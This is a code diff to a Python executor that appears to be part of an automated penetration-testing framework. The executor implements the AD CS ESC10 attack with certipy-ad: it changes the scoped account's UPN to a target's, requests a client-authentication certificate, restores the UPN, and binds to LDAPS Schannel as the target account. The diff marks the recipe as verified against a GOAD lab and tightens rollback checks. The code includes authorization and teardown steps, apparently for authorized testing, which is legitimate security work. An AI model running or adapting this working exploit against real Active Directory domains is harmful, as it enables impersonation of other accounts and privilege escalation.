@@ -1,8 +1,9 @@
 """ESC10 Schannel UPN-mapping path using the scoped identity's own certificate.
 
 The active identity must be the enrollable account whose UPN can be changed.
-The executor records its original UPN, temporarily sets the target UPN, requests
-a client-authentication certificate, restores and verifies the original UPN,
+The executor records its original UPN (including confirmed absence), temporarily
+sets the target UPN, requests a client-authentication certificate, restores and
+verifies the original UPN state,
 then checks whether LDAPS Schannel maps the certificate to the target account.
 Only this self-account path is implemented. The server's mapping registry value
 is not assumed: a successful mapped Schannel bind is the terminal proof.
@@ -20,6 +21,7 @@ from .base import StepRecord, redact_argv
 
 
 _UPN = re.compile(r"^\s*userPrincipalName\s*:\s*(\S+)\s*$", re.I | re.M)
+_ACCOUNT_READ = re.compile(r"Reading attributes for\b", re.I)
 _UPDATED = re.compile(r"Successfully updated\b", re.I)
 _CERT_UPN = re.compile(r"Got certificate with UPN\s*['\"]?([^'\"\s]+)", re.I)
 _SAN_UPN = re.compile(r"SAN UPN:\s*['\"]?([^'\"\s]+)", re.I)
@@ -28,10 +30,10 @@ _SCHANNEL_ID = re.compile(r"Authenticated to [^\n]+ as:\s*['\"]?u:([^'\"\s]+)", 
 
 class ADCSESC10Executor(ADCSESC1Executor):
     technique = "ADCS-ESC10"
-    verified_recipe = False
+    verified_recipe = True  # GOAD fixture-proven; stock tywin lacks self-UPN write
     recovers_credentials = False
-    recipe_ref = ("UNVERIFIED ADCS-ESC10 self-account UPN path: read original UPN; "
-                  "set target UPN; request User certificate; restore original UPN "
+    recipe_ref = ("GOAD-fixture-verified ADCS-ESC10 self-account UPN path: read original UPN or absence; "
+                  "set target UPN; request User certificate; restore original UPN state "
                   "with independent read-back; certipy auth -ldap-shell must bind "
                   "as the target; destroy issued PFX")
 
@@ -46,10 +48,10 @@ class ADCSESC10Executor(ADCSESC1Executor):
     def steps_preview(self, ctx, finding, params):
         v = values(params)
         return [
-            "certipy-ad account read -user <scoped-account> (record original UPN)",
+            "certipy-ad account read -user <scoped-account> (record original UPN or confirmed absence)",
             f"certipy-ad account update -user <scoped-account> -upn {self._upn(v['impersonate'], ctx.config.domain)}",
             f"certipy-ad req -ca {v['ca']} -template {v['template']} -target {v['ca_host']}",
-            "certipy-ad account update -upn <original> + independent account read-back",
+            "certipy-ad account update -upn <original-or-empty> + independent account read-back",
             "certipy-ad auth -pfx *** -ldap-shell (Schannel must map to target)",
             "ROLLBACK: destroy issued PFX and verify original UPN remains restored",
         ]
@@ -77,15 +79,18 @@ class ADCSESC10Executor(ADCSESC1Executor):
                 "-dc-ip", cfg.dc_ip, "-user", sam]
         res = ctx.runner.run(argv, timeout=cfg.tool_timeout_s)
         output = (res.stdout or "") + (res.stderr or "")
-        match = _UPN.search(output) if res.returncode == 0 else None
+        read_ok = res.returncode == 0 and bool(_ACCOUNT_READ.search(output))
+        match = _UPN.search(output) if read_ok else None
         if steps is not None:
-            steps.append(StepRecord("account_read", bool(match), redact_argv(argv), res.returncode))
-        return match.group(1) if match else None
+            steps.append(StepRecord("account_read", read_ok, redact_argv(argv), res.returncode,
+                                    note="UPN present" if match else "UPN absent" if read_ok
+                                         else "account read unconfirmed"))
+        return read_ok, (match.group(1) if match else None)
 
     def _account_update(self, ctx, sam, upn, steps=None):
         cfg = ctx.config
         argv = ["certipy-ad", "account", "update", *self._victim_auth(cfg),
-                "-dc-ip", cfg.dc_ip, "-user", sam, "-upn", upn]
+                "-dc-ip", cfg.dc_ip, "-user", sam, "-upn", upn or ""]
         res = ctx.runner.run(argv, timeout=cfg.tool_timeout_s)
         ok = res.returncode == 0 and bool(_UPDATED.search(
             (res.stdout or "") + (res.stderr or "")))
@@ -98,8 +103,10 @@ class ADCSESC10Executor(ADCSESC1Executor):
             return False
         updated = self._account_update(ctx, obligation["account"],
                                        obligation["original_upn"], steps)
-        observed = self._account_read(ctx, obligation["account"], steps)
-        return updated and observed is not None and observed.casefold() == obligation["original_upn"].casefold()
+        read_ok, observed = self._account_read(ctx, obligation["account"], steps)
+        original = obligation["original_upn"]
+        return updated and read_ok and (observed.casefold() == original.casefold()
+                                       if original is not None else observed is None)
 
     def execute(self, ctx, finding, params):
         cfg, v = ctx.config, values(params)
@@ -115,9 +122,9 @@ class ADCSESC10Executor(ADCSESC1Executor):
         def finish(terminal=None, complete=False):
             return self._artifact(steps, gate, mutation, terminal, complete, errors)
 
-        original = self._account_read(ctx, sam, steps)
-        if not original or original.casefold() == target_upn.casefold():
-            errors.append("original_upn_unavailable_or_already_target")
+        read_ok, original = self._account_read(ctx, sam, steps)
+        if not read_ok or (original is not None and original.casefold() == target_upn.casefold()):
+            errors.append("original_upn_unconfirmed_or_already_target")
             return finish()
         verdict = ctx.authorizer.authorize(
             "adcs_account_upn_write", {"account": sam, "target_upn": target_upn})
@@ -134,10 +141,20 @@ class ADCSESC10Executor(ADCSESC1Executor):
         }
         if not self._account_update(ctx, sam, target_upn, steps):
             errors.append("upn_update_failed")
+            # A failed write can still have applied. Read back before deciding
+            # whether teardown is required; an unchanged original is clean.
+            read_ok, observed = self._account_read(ctx, sam, steps)
+            unchanged = read_ok and (observed.casefold() == original.casefold()
+                                     if original is not None and observed is not None
+                                     else original is None and observed is None)
+            if unchanged:
+                ctx._pending_teardown = None
+            else:
+                mutation["applied"] = True
             return finish()
         mutation["applied"] = True
-        observed = self._account_read(ctx, sam, steps)
-        if observed is None or observed.casefold() != target_upn.casefold():
+        read_ok, observed = self._account_read(ctx, sam, steps)
+        if not read_ok or observed is None or observed.casefold() != target_upn.casefold():
             errors.append("upn_write_not_confirmed")
             return finish()
 
